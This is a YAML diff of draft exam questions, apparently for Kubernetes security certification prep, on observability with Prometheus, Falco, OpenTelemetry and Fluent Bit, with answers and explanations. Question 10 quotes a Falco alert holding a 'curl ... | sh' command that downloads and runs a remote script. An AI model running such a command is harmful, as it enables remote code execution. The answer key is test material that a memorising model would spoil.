@@ -1,0 +1,301 @@
+chapter: 53-observability
+questions:
+  # ------------------------------------------------------------------ 1
+  - id: kcsa-qz-53-01
+    objective: "5.3.1"
+    difficulty: 1
+    status: draft
+    type: single
+    stem:
+      en: |
+        How does a Prometheus server normally collect metrics from the components it monitors?
+    body:
+      options:
+        - { id: a, text: { en: "It pulls them over HTTP from each target's metrics endpoint" } }
+        - { id: b, text: { en: "Each target pushes every sample to it over the OTLP protocol" } }
+        - { id: c, text: { en: "It reads them from the log files that Fluent Bit forwards" } }
+        - { id: d, text: { en: "It extracts them from the API server's audit events" } }
+    answer: { optionId: a }
+    explanation:
+      correct:
+        en: |
+          Prometheus collects time series through a pull model over HTTP: it scrapes the `/metrics` endpoints of its targets at regular intervals and stores the samples for PromQL queries and alert rules. Pushing is only supported through an intermediary gateway for short-lived jobs.
+      options:
+        b: { en: "OTLP is the OpenTelemetry protocol; Prometheus's own model is to scrape targets, not to receive their pushes." }
+        c: { en: "Fluent Bit forwards logs; Prometheus stores numeric metrics, not log files." }
+        d: { en: "Audit events record API requests; Prometheus doesn't build its metrics from them." }
+    references:
+      - title: Overview | Prometheus
+        url: https://prometheus.io/docs/introduction/overview/
+
+  # ------------------------------------------------------------------ 2
+  - id: kcsa-qz-53-02
+    objective: "5.3.2"
+    difficulty: 1
+    status: draft
+    type: single
+    stem:
+      en: |
+        Falco captures a system call made by a process on a node, yet its alert names the namespace and Pod of the container. Where does this information come from?
+    body:
+      options:
+        - { id: a, text: { en: "From the Pod's environment variables, which the process sends with each call" } }
+        - { id: b, text: { en: "From the container's stdout, which the kubelet attaches to the event" } }
+        - { id: c, text: { en: "From metadata that Falco adds from the container runtime and Kubernetes" } }
+        - { id: d, text: { en: "From an audit event that the API server emits for every system call" } }
+    answer: { optionId: c }
+    explanation:
+      correct:
+        en: |
+          Falco enriches the raw kernel events with contextual metadata from container runtimes and Kubernetes: container ID and image, Pod name, namespace. That is what lets an alert point responders directly to the workload involved.
+      options:
+        a: { en: "A system call carries no Pod environment; the mapping to a Pod is done by Falco after it captures the event." }
+        b: { en: "Container output isn't part of a system call event, and the kubelet doesn't send anything to Falco." }
+        d: { en: "The API server audits API requests only; it knows nothing about the system calls that processes make on the nodes." }
+    references:
+      - title: The Falco Project | Falco
+        url: https://falco.org/docs/
+
+  # ------------------------------------------------------------------ 3
+  - id: kcsa-qz-53-03
+    objective: "5.3.1"
+    difficulty: 2
+    status: draft
+    type: single
+    stem:
+      en: |
+        Example Corp's services emit traces and metrics in different formats, and each team runs its own vendor agent. The security team wants one vendor-neutral component in each cluster that receives this telemetry, filters sensitive attributes, and sends it to both the SIEM and the observability back end.
+
+        What should they deploy?
+    body:
+      options:
+        - { id: a, text: { en: "A Prometheus server with one scrape job per service" } }
+        - { id: b, text: { en: "The OpenTelemetry Collector with one exporter per back end" } }
+        - { id: c, text: { en: "Falco with a plugin for each telemetry format" } }
+        - { id: d, text: { en: "Alertmanager with one receiver per back end" } }
+    answer: { optionId: b }
+    explanation:
+      correct:
+        en: |
+          The OpenTelemetry Collector is a vendor-agnostic way to receive, process and export telemetry. It accepts OTLP and other formats, can transform or drop attributes in its processors, and exports to one or more back ends, which removes the need to run several vendor agents.
+      options:
+        a: { en: "Prometheus scrapes and stores metrics; it doesn't receive traces or forward telemetry to a SIEM." }
+        c: { en: "Falco plugins add event sources for security rules; Falco isn't a telemetry pipeline for traces and metrics." }
+        d: { en: "Alertmanager routes alerts that Prometheus fires; it doesn't receive or export traces and metrics." }
+    references:
+      - title: Collector | OpenTelemetry
+        url: https://opentelemetry.io/docs/collector/
+
+  # ------------------------------------------------------------------ 4
+  - id: kcsa-qz-53-04
+    objective: "5.3.3"
+    difficulty: 2
+    status: draft
+    type: single
+    stem:
+      en: |
+        Fluent Bit forwards container logs and audit events from every node to a central collector over a plaintext TCP connection, and the collector accepts data from any sender on the network. Which risk does this create, and what reduces it?
+    body:
+      options:
+        - { id: a, text: { en: "Logs fill the node's disk; raise the kubelet's log rotation size" } }
+        - { id: b, text: { en: "Logs arrive out of order; synchronize the node clocks with NTP" } }
+        - { id: c, text: { en: "Logs can be read or forged in transit; use TLS and authenticated agents" } }
+        - { id: d, text: { en: "Logs contain secret values; audit Secrets at the Metadata level" } }
+    answer: { optionId: c }
+    explanation:
+      correct:
+        en: |
+          On a plaintext connection, anyone on the network path can read the logs, and a collector that accepts any sender lets an attacker inject fake events or drown real ones. Encrypting the connection with TLS and authenticating the agents keeps logs confidential and trustworthy in transit.
+      options:
+        a: { en: "Forwarding doesn't fill the node's disk, and rotation settings do nothing for data exposed on the network." }
+        b: { en: "Clock synchronization matters for correlation, but it doesn't protect logs that travel in plaintext." }
+        d: { en: "Auditing Secrets at Metadata keeps values out of the log, but the logs would still be readable and forgeable in transit." }
+    references:
+      - title: Cloud Native Security and Kubernetes | Kubernetes
+        url: https://kubernetes.io/docs/concepts/security/cloud-native-security/
+
+  # ------------------------------------------------------------------ 5
+  - id: kcsa-qz-53-05
+    objective: "5.3.2"
+    difficulty: 2
+    status: draft
+    type: single
+    stem:
+      en: |
+        Falco runs as a DaemonSet with its default outputs, so its alerts appear only in the logs of the Falco Pods. The security team wants Falco itself to send each alert directly to the SIEM's HTTPS collector, so that an attacker who controls a node can't erase it locally, and no other component may be added.
+
+        What should the team configure?
+    body:
+      options:
+        - { id: a, text: { en: "Falco's syslog output, writing to the syslog daemon of each node" } }
+        - { id: b, text: { en: "A Prometheus scrape job on the Falco Pods, forwarding to the SIEM" } }
+        - { id: c, text: { en: "Falco's k8saudit plugin, configured with the SIEM collector's URL" } }
+        - { id: d, text: { en: "Falco's HTTP output, configured with the SIEM collector's URL" } }
+    answer: { optionId: d }
+    explanation:
+      correct:
+        en: |
+          Falco supports several alert outputs: standard output, a file, syslog, a spawned program and an HTTP(S) endpoint. The HTTP output sends each alert off the node as soon as it is raised, without any extra component.
+      options:
+        a: { en: "Syslog keeps the alert on the node itself, where an attacker who controls the node can delete it." }
+        b: { en: "Prometheus scrapes metrics, not individual alerts, and it would be an additional component." }
+        c: { en: "The k8saudit plugin is an event source that brings audit events into Falco; it doesn't send alerts anywhere." }
+    references:
+      - title: The Falco Project | Falco
+        url: https://falco.org/docs/
+
+  # ------------------------------------------------------------------ 6
+  - id: kcsa-qz-53-06
+    objective: "5.3.3"
+    difficulty: 3
+    status: draft
+    type: single
+    stem:
+      en: |
+        An attacker gains root on `node-7`, kills the Fluent Bit process there, and only then starts working. Logs from the other nodes keep flowing, and the central log store simply receives nothing more from `node-7`. Nobody notices for two days.
+
+        Which control would have revealed the attack quickly?
+    body:
+      options:
+        - { id: a, text: { en: "A one-year retention policy on the central log store" } }
+        - { id: b, text: { en: "An audit policy that logs every request at `RequestResponse`" } }
+        - { id: c, text: { en: "A larger `containerLogMaxSize` on the kubelet of each node" } }
+        - { id: d, text: { en: "An alert that fires when a log source stops sending data" } }
+    answer: { optionId: d }
+    explanation:
+      correct:
+        en: |
+          Killing the collection agent is a classic first move, and silence looks like a quiet node. Monitoring each source for gaps, and alerting when a node's agent or the audit backend stops sending, turns the missing data itself into a signal while the attack is still under way.
+      options:
+        a: { en: "Retention keeps what was received; it can't reveal that `node-7` stopped sending." }
+        b: { en: "More detailed audit events help only if the attacker uses the API, and nothing in them flags the silent node." }
+        c: { en: "Bigger local files stay on the node that the attacker controls; they don't raise any alarm." }
+    references:
+      - title: Cloud Native Security and Kubernetes | Kubernetes
+        url: https://kubernetes.io/docs/concepts/security/cloud-native-security/
+
+  # ------------------------------------------------------------------ 7
+  - id: kcsa-qz-53-07
+    objective: "5.3.2"
+    difficulty: 3
+    status: draft
+    type: single
+    stem:
+      en: |
+        Example Corp's hardened nodes run a recent Linux kernel and refuse to load any kernel module that isn't part of the node image. The security team must deploy Falco to alert on suspicious system calls in containers, and the node image must not change.
+
+        How should Falco capture the system calls?
+    body:
+      options:
+        - { id: a, text: { en: "With the kernel module driver, built for the node's kernel version" } }
+        - { id: b, text: { en: "With the modern eBPF probe, which is embedded in Falco" } }
+        - { id: c, text: { en: "With the k8saudit plugin, which receives the events from the API server" } }
+        - { id: d, text: { en: "With the `nodriver` engine, which reads the calls from the container logs" } }
+    answer: { optionId: b }
+    explanation:
+      correct:
+        en: |
+          Falco's default driver is the modern eBPF probe. It is embedded in Falco, so nothing has to be downloaded or built, and it uses the kernel's eBPF support instead of loading a kernel module; recent kernels (usually 5.8 or later) have the features it needs.
+      options:
+        a: { en: "The kernel module has to be loaded into the kernel, which these nodes refuse." }
+        c: { en: "The k8saudit plugin provides Kubernetes audit events, not the system calls made by processes on the nodes." }
+        d: { en: "Running without a driver means no system call events at all; that mode is for plugin sources only." }
+    references:
+      - title: Kernel Events | Falco
+        url: https://falco.org/docs/concepts/event-sources/kernel/
+      - title: Event Sources | Falco
+        url: https://falco.org/docs/concepts/event-sources/
+
+  # ------------------------------------------------------------------ 8
+  - id: kcsa-qz-53-08
+    objective: "5.3.3"
+    difficulty: 3
+    status: draft
+    type: single
+    stem:
+      en: |
+        The Fluent Bit agents of every node write logs to an object storage bucket outside the cluster, over TLS. They all use one storage credential that can write and delete objects. An attacker steals this credential from a compromised node and deletes the logs of the previous week.
+
+        Which change protects the collected logs against this attack?
+    body:
+      options:
+        - { id: a, text: { en: "Encrypt the objects in the bucket with a key held by the security team" } }
+        - { id: b, text: { en: "Flush the agents' buffers to the bucket every second instead of every minute" } }
+        - { id: c, text: { en: "Make the bucket write-once with a retention lock and agents add-only" } }
+        - { id: d, text: { en: "Replace TLS with mutual TLS between the agents and the storage service" } }
+    answer: { optionId: c }
+    explanation:
+      correct:
+        en: |
+          The logs already left the node; the weakness is that the agents' credential can erase them. Write-once (WORM) storage with a retention lock, and agent credentials that can only add objects, mean that a stolen credential can no longer delete or overwrite evidence.
+      options:
+        a: { en: "Encryption at rest protects confidentiality; a credential with delete rights can still remove the encrypted objects." }
+        b: { en: "Faster forwarding narrows what is lost on the node, but the attacker deletes logs that are already in the bucket." }
+        d: { en: "Mutual TLS authenticates the agents, but the attacker uses a legitimate agent credential, which still has delete rights." }
+    references:
+      - title: Cloud Native Security and Kubernetes | Kubernetes
+        url: https://kubernetes.io/docs/concepts/security/cloud-native-security/
+
+  # ------------------------------------------------------------------ 9
+  - id: kcsa-qz-53-09
+    objective: "5.3.1"
+    difficulty: 3
+    status: draft
+    type: single
+    stem:
+      en: |
+        A Prometheus server runs in the `monitoring` namespace under the ServiceAccount `prometheus`. Its scrapes of the kube-apiserver `/metrics` endpoint fail with `403 Forbidden`. The cluster uses RBAC, and permissions must follow least privilege.
+
+        What should the administrator do?
+    body:
+      options:
+        - { id: a, text: { en: "Bind `prometheus` to a ClusterRole that allows `get` on the non-resource URL `/metrics`" } }
+        - { id: b, text: { en: "Bind `prometheus` to a Role in `kube-system` that allows `get` on the path `/metrics`" } }
+        - { id: c, text: { en: "Bind `prometheus` to the `cluster-admin` ClusterRole with a ClusterRoleBinding" } }
+        - { id: d, text: { en: "Allow anonymous requests and grant `system:anonymous` `get` on the path `/metrics`" } }
+    answer: { optionId: a }
+    explanation:
+      correct:
+        en: |
+          With RBAC, reading component metrics requires an identity with a ClusterRole that allows `get` on the non-resource URL `/metrics`. Binding only that rule to the `prometheus` ServiceAccount lets it scrape without any other permission.
+      options:
+        b: { en: "`/metrics` isn't a namespaced resource; non-resource URLs can only be granted by a ClusterRole, so a Role can't express this rule." }
+        c: { en: "`cluster-admin` would work but grants full control of the cluster, far beyond reading metrics." }
+        d: { en: "Metrics reveal internal names and topology; opening them to unauthenticated clients exposes them to anyone who can reach the API server." }
+    references:
+      - title: Metrics For Kubernetes System Components
+        url: https://kubernetes.io/docs/concepts/cluster-administration/system-metrics/
+
+  # ------------------------------------------------------------------ 10
+  - id: kcsa-qz-53-10
+    objective: "5.3.3"
+    difficulty: 3
+    status: draft
+    type: single
+    stem:
+      en: |
+        Falco raises the alert below. The audit log, whose webhook backend reported no errors, contains no `pods/exec` request on any Pod of `shop` that day.
+
+        ```text
+        11:47:03 Warning Shell spawned in a container (user=www-data k8s.ns=shop k8s.pod=web-7d9f8 proc.name=sh proc.pname=java cmdline=sh -c curl http://203.0.113.7/x | sh)
+        ```
+
+        What is the most likely explanation?
+    body:
+      options:
+        - { id: a, text: { en: "An administrator used `kubectl exec`, and exec requests by `cluster-admin` users are never audited" } }
+        - { id: b, text: { en: "The kubelet ran an exec liveness probe, and Falco reports every probe command as a shell" } }
+        - { id: c, text: { en: "Falco linked the event to the wrong Pod, because system call events carry no container data" } }
+        - { id: d, text: { en: "The Java application was exploited, and its own process started the shell to fetch a payload" } }
+    answer: { optionId: d }
+    explanation:
+      correct:
+        en: |
+          Correlating the two sources tells the story: no exec went through the API, and the shell's parent is the application's `java` process, running as the application user and downloading a script. This points to remote code execution in the application; responders should examine its logs and incoming requests around 11:47 and isolate the Pod.
+      options:
+        a: { en: "The audit policy applies to every user; `cluster-admin` doesn't bypass auditing, and an exec would show `pods/exec` in the log." }
+        b: { en: "A probe command isn't started by the application's process, and a liveness probe doesn't download and run a remote script." }
+        c: { en: "Falco enriches kernel events with container and Kubernetes metadata, so the Pod attribution is reliable." }
+    references:
+      - title: The Falco Project | Falco
+        url: https://falco.org/docs/
